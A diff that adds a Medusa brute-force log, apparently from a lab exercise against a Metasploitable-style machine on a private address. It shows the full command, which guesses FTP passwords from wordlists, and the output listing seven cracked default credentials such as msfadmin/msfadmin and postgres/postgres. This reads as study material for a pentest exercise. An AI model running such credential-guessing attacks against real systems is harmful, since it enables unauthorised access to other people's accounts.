@@ -1,0 +1,10 @@
+# Medusa v.2.3 (2026-12-19 21:04:04)
+# medusa -h 192.168.56.102 -U wordlists/usuarios.txt -P wordlists/senhas.txt -M ftp -t 4 -n 21 -O resultados/ftp_resultado.log 
+2026-12-19 21:04:04 ACCOUNT FOUND: [ftp] Host: 192.168.56.102 User: msfadmin Password: msfadmin [SUCCESS]
+2026-12-19 21:04:38 ACCOUNT FOUND: [ftp] Host: 192.168.56.102 User: user Password: user [SUCCESS]
+2026-12-19 21:04:38 ACCOUNT FOUND: [ftp] Host: 192.168.56.102 User: postgres Password: postgres [SUCCESS]
+2026-12-19 21:05:38 ACCOUNT FOUND: [ftp] Host: 192.168.56.102 User: ftp Password: msfadmin [SUCCESS]
+2026-12-19 21:05:38 ACCOUNT FOUND: [ftp] Host: 192.168.56.102 User: ftp Password: root [SUCCESS]
+2026-12-19 21:05:38 ACCOUNT FOUND: [ftp] Host: 192.168.56.102 User: ftp Password: user [SUCCESS]
+2026-12-19 21:07:13 ACCOUNT FOUND: [ftp] Host: 192.168.56.102 User: service Password: service [SUCCESS]
+# Medusa has finished (2026-12-19 21:14:10).
